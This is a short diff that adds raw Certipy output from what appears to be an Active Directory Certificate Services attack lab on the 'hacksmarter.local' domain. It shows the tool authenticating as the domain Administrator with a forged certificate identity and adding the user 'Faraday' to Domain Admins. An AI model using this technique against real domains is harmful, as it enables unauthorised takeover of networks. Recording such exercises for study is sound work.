@@ -1,0 +1,13 @@
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: 'administrator@hacksmarter.local'
+[*]     SAN URL SID: 'S-1-5-21-3154413470-3340737026-2748725799-500'
+[*]     Security Extension SID: 'S-1-5-21-3154413470-3340737026-2748725799-500'
+[*] Connecting to 'ldaps://10.0.21.178:636'
+[*] Authenticated to '10.0.21.178' as: 'u:HACKSMARTER\\Administrator'
+Type help for list of commands
+
+# Adding user: Faraday to group Domain Admins result: OK
+
+# Bye!
